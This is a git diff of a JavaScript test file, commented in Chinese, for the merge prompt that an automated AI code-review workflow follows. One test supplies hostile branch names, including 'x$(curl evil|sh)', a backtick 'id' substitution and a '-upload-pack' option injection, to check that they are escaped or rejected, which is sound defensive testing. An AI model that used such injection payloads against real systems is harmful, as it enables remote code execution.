@@ -336,11 +336,105 @@ check("修复提示词：源码里自带 ``` 时换个更长的围栏（不然�
   assert.equal(lines[fenceAt[fenceAt.length - 1]], "   ````", "闭围栏");
 });
 
-check("合并提示词：只让它合并、别顺手干别的", () => {
-  const text = mergePrompt({ pr: 747, rounds: 4, models: "A / B" });
-  assert.match(text, /gh pr merge 747 --merge/);
-  assert.match(text, /不要拉本地 main/);
+const mergeArgs = (over = {}) => ({
+  pr: 747,
+  rounds: 4,
+  models: "A / B",
+  cwd: "/repo-wt/feat/x",
+  branch: "feat/x",
+  repo: "/repo",
+  created: true,
+  ...over,
+});
+
+check("合并提示词：先解冲突、跑检查、合完删本次新建的检出", () => {
+  const text = mergePrompt(mergeArgs());
   assert.ok(text.startsWith(AUTO_MARK));
+  assert.match(text, /gh pr merge 747 --merge/);
+  // gh 2.100 的 `pr view --json` 没有 `merged` 这个字段（只有 state / mergedAt），写错会让会话第一步就报错。
+  assert.match(text, /--json state,mergeable,isDraft,baseRefName/);
+  assert.match(text, /--json state -q \.state/);
+  assert.doesNotMatch(text, /--json merged/);
+  assert.match(text, /git -C '.*' merge origin\//);
+  // 冲突后索引里是 unmerged，不 add 直接 commit 会被 git 拒；顺序也栓死：add → commit → push。
+  assert.match(text, /git -C '.*' add -A/);
+  assert.ok(
+    text.indexOf(" add -A") < text.indexOf("commit --no-edit") && text.indexOf("commit --no-edit") < text.indexOf("push origin '"),
+    "先 add、再 commit、最后 push",
+  );
+  assert.match(text, /git -C '.*' push origin 'feat\/x'/);
+  assert.match(text, /gh pr checks 747 --watch/, "推过代码要等新一轮 checks 跑完再合");
+  // 不 cd 进去：shell cwd 不保证跨调用保留，cd 进别处会把 base 合进别的检出。
+  assert.match(text, /不要 `cd` 进去/);
+  // 没有 CI 的仓库不能只靠“没 checks 就算过”：本地检查至少真跑过一项，否则不许自动合。
+  assert.match(text, /至少真跑过一项/);
+  assert.match(text, /没有任何可跑的检查/);
+  assert.match(text, /pwd -P/);
+  assert.doesNotMatch(text, /`cd "\/repo-wt\/feat\/x"`/);
+  assert.match(text, /不要拉本地 main/);
+});
+
+check("合并提示词：仓库里有删除脚本就点名用它，没有就停下不删（不用裸 git worktree remove）", () => {
+  // 不能拿 "/repo" 当反例：Windows 上它解析到当前盘符根，机器上正好有那个目录时用例会无故变红。
+  const bareRepo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-bare-"));
+  const repo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-repo-"));
+  try {
+    const bare = mergePrompt(mergeArgs({ repo: bareRepo }));
+    assert.match(bare, /没有 tools\/worktree-remove\.mjs/);
+    // AGENTS.md：删 worktree 一律走脚本，裸 `git worktree remove` 会顺着合链接删主检出。
+    assert.doesNotMatch(bare, /再 `git worktree remove/);
+    assert.match(bare, /不要用裸 `git worktree remove`/);
+    assert.match(bare, /停下报告/);
+    fs.mkdirSync(path.join(repo, "tools"));
+    fs.writeFileSync(path.join(repo, "tools", "worktree-remove.mjs"), "");
+    const text = mergePrompt(mergeArgs({ repo }));
+    assert.match(text, /node '.*worktree-remove\.mjs'/, "有脚本时用 node 跑它");
+    assert.doesNotMatch(text, /git worktree remove/);
+    // `repo` 写成相对路径时，点名的那条命令必须已拼成绝对路径：命令是 AI 在**它自己的** cwd 里执行的，
+    // 相对路径会指到别处去（而且 hasTool 的判断也跟着桥进程的 cwd 跑）。
+    const parent = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-rel-"));
+    const prevCwd = process.cwd();
+    try {
+      fs.mkdirSync(path.join(parent, "co", "tools"), { recursive: true });
+      fs.writeFileSync(path.join(parent, "co", "tools", "worktree-remove.mjs"), "");
+      process.chdir(parent);
+      const rel = mergePrompt(mergeArgs({ repo: "co" }));
+      assert.match(rel, /node '.*[\\/]co[\\/]tools[\\/]worktree-remove\.mjs'/, "相对 repo 也要拼成绝对路径");
+    } finally {
+      process.chdir(prevCwd);
+      fs.rmSync(parent, { recursive: true, force: true });
+    }
+  } finally {
+    fs.rmSync(bareRepo, { recursive: true, force: true });
+    fs.rmSync(repo, { recursive: true, force: true });
+  }
+});
+
+check("合并提示词：分支名与路径进命令前先转义，危险分支名不拼命令", () => {
+  const weird = mergePrompt(mergeArgs({ cwd: "/repo-wt/it's wt" }));
+  assert.match(weird, /git -C '\/repo-wt\/it'\\''s wt'/, "单引号包裹并把单引号转义");
+  // `$()`、反引号在 git 分支名里是合法的，靠转义挡住：进命令时必须在单引号里。
+  const evil = mergePrompt(mergeArgs({ branch: "x$(curl evil|sh)" }));
+  assert.match(evil, /push origin 'x\$\(curl evil\|sh\)'/);
+  assert.doesNotMatch(evil, /push origin x\$/);
+  const backtick = mergePrompt(mergeArgs({ branch: "x`id`" }));
+  assert.match(backtick, /push origin 'x`id`'/);
+  const dash = mergePrompt(mergeArgs({ branch: "-upload-pack=/x" }));
+  assert.doesNotMatch(dash, /push origin/, "开头是 - 会被 git 当选项，不拼命令直接停");
+  assert.match(dash, /停下报告/);
+  // 合法的非 ASCII / 特殊字符分支名不能被当成危险名字拦掉（否则自动合并对它们永久失效）。
+  for (const name of ["feat/修复", "release@2", "_wip", "feat/a+b", "feat/50%"]) {
+    const t = mergePrompt(mergeArgs({ branch: name }));
+    assert.match(t, /push origin '/, `合法分支名 ${name} 应当能合`);
+  }
+  // 分支名不合法时，本次新建的检出仍然要有第 6 步（能不能真删取决于仓库里有没有脚本）。
+  assert.match(dash, /删掉本次自动评审新建的那份检出/, "坏分支名下也要给出第 6 步");
+});
+
+check("合并提示词：检出不是本次新建的就明确不许删", () => {
+  const text = mergePrompt(mergeArgs({ created: false }));
+  assert.match(text, /不要删/);
+  assert.doesNotMatch(text, /worktree-remove/);
 });
 
 check("whereOf 四种范围各说各的", () => {
@@ -362,6 +456,7 @@ check("旧状态 / 半截写入补齐成现在的形状", () => {
   const s = normalizeAuto({ session: "s1", config: { mode: "nonsense", maxRounds: 1 }, rounds: [{ n: 1, status: "weird" }] });
   assert.equal(s.config.mode, "workspace");
   assert.equal(s.config.maxRounds, 10);
+  assert.equal(s.config.created, false, "老状态没有这个字段：当成「不是本次新建」，不删检出");
   assert.equal(s.rounds[0].status, "running");
   assert.equal(s.status, "paused");
   assert.equal(s.merge.state, "waiting");
@@ -1369,8 +1464,8 @@ check("checks 闸：有一条不是 success 就不过，并把名字说出来", 
   assert.equal(checksGate([{ name: "build", state: "pending" }], true).ok, false);
 });
 
-check("checks 闸：mergeable === false 直接不过；null（还在算）不预判", () => {
-  assert.equal(checksGate([], false).ok, false);
+check("checks 闸：有冲突也放行（交给合并那一步去解），checks 红仍挡", () => {
+  assert.equal(checksGate([], false).ok, true, "D470：冲突由合并提示词先解再合");
   assert.equal(checksGate([], null).ok, true, "null 是 GitHub 还没算完，交给真合并那一步去报错");
   assert.equal(checksGate([], true).ok, true);
 });
